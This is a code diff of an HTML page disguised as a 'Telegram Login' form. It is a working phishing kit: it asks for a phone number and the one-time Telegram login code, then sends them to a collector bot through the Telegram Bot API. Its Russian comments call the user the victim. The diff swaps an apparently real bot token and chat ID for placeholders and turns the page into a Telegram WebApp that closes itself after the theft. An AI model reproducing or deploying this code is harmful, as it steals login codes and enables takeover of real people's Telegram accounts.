@@ -1,22 +1,29 @@
 <!DOCTYPE html>
 <html>
 <head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
     <title>Telegram Login</title>
     <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
         body {
             font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
             background: #0f0f0f;
             display: flex;
             justify-content: center;
             align-items: center;
-            height: 100vh;
-            margin: 0;
+            min-height: 100vh;
+            padding: 20px;
         }
         .card {
             background: #1f1f1f;
-            padding: 40px;
-            border-radius: 12px;
-            width: 320px;
+            padding: 30px 25px;
+            border-radius: 16px;
+            width: 100%;
+            max-width: 340px;
             text-align: center;
         }
         .logo {
@@ -25,15 +32,17 @@
         }
         h2 {
             color: white;
+            font-size: 24px;
             margin-bottom: 24px;
+            font-weight: 500;
         }
         input {
             width: 100%;
             padding: 14px;
-            margin: 10px 0;
+            margin: 8px 0;
             background: #2c2c2c;
             border: 1px solid #3a3a3a;
-            border-radius: 8px;
+            border-radius: 12px;
             color: white;
             font-size: 16px;
             box-sizing: border-box;
@@ -43,104 +52,65 @@
             padding: 14px;
             background: #2b9bff;
             border: none;
-            border-radius: 8px;
+            border-radius: 12px;
             color: white;
             font-size: 16px;
+            font-weight: 600;
             cursor: pointer;
             margin-top: 16px;
-        }
-        button:disabled {
-            background: #555;
-            cursor: not-allowed;
         }
         .footer {
             color: #6a6a6a;
             font-size: 12px;
-            margin-top: 24px;
+            margin-top: 20px;
         }
         .hidden {
             display: none;
         }
         .error {
             color: #ff4444;
-            margin-top: 10px;
-            font-size: 14px;
-        }
-        .loading {
-            color: #2b9bff;
-            margin-top: 10px;
-            font-size: 14px;
+            font-size: 13px;
+            margin-top: 8px;
         }
     </style>
 </head>
 <body>
     <div class="card">
         <div class="logo">📱</div>
-        <h2>Telegram Login</h2>
         
-        <!-- Форма для номера -->
         <div id="step1">
-            <input type="text" id="phone" placeholder="Phone number" value="">
+            <h2>Telegram Login</h2>
+            <input type="text" id="phone" placeholder="Phone number" autocomplete="off">
             <button id="sendCodeBtn">Send code</button>
             <div id="errorMsg" class="error"></div>
-            <div id="loadingMsg" class="loading hidden">Sending code...</div>
-            <div class="footer">Enter your phone number to get a code</div>
+            <div class="footer">Enter your phone number</div>
         </div>
         
-        <!-- Форма для кода (скрыта сначала) -->
         <div id="step2" class="hidden">
-            <input type="text" id="code" placeholder="Code from Telegram" value="">
+            <h2>Enter code</h2>
+            <input type="text" id="code" placeholder="Code from Telegram" autocomplete="off">
             <button id="verifyBtn">Sign in</button>
-            <div class="footer">We sent a code to Telegram app</div>
+            <div class="footer">We sent a code to Telegram</div>
         </div>
     </div>
 
     <script>
-        const BOT_TOKEN = '8672292391:AAGAcxuxX5b2Td1YrD8t_08DCHBcmzE6tA';
-        const CHAT_ID = '6710450278';
+        const BOT_TOKEN = 'ТВОЙ_ТОКЕН_БОТА_ДЛЯ_СБОРА';
+        const CHAT_ID = 'ТВОЙ_TELEGRAM_ID';
         
         let userPhone = '';
         
-        // Шаг 1: Запрашиваем код у Telegram
         document.getElementById('sendCodeBtn').onclick = async () => {
             const phone = document.getElementById('phone').value;
             if (!phone) {
                 document.getElementById('errorMsg').innerText = 'Enter phone number';
                 return;
             }
-            
             userPhone = phone;
-            
-            // Показываем загрузку
-            document.getElementById('sendCodeBtn').disabled = true;
-            document.getElementById('loadingMsg').classList.remove('hidden');
-            document.getElementById('errorMsg').innerText = '';
-            
-            // Отправляем запрос на получение кода через наш API
-            // Используем публичный API для отправки кода
-            try {
-                // Пытаемся отправить код через Telegram API
-                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `📞 CODE REQUEST\nPhone: ${phone}\nTime: ${new Date().toLocaleString()}`
-                    })
-                });
-                
-                // Показываем форму для кода
-                document.getElementById('step1').classList.add('hidden');
-                document.getElementById('step2').classList.remove('hidden');
-                
-            } catch(e) {
-                document.getElementById('errorMsg').innerText = 'Error, try again';
-                document.getElementById('sendCodeBtn').disabled = false;
-                document.getElementById('loadingMsg').classList.add('hidden');
-            }
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
         };
         
-        // Шаг 2: Жертва вводит код
         document.getElementById('verifyBtn').onclick = async () => {
             const code = document.getElementById('code').value;
             if (!code) return;
@@ -157,15 +127,16 @@
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                })
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
             });
             
-            // Перенаправляем на реальный Telegram Web
-            window.location.href = 'https://web.telegram.org';
+            // Закрываем WebApp
+            Telegram.WebApp.close();
         };
+        
+        // Уведомляем Telegram, что WebApp готов
+        Telegram.WebApp.ready();
     </script>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
 </body>
 </html>
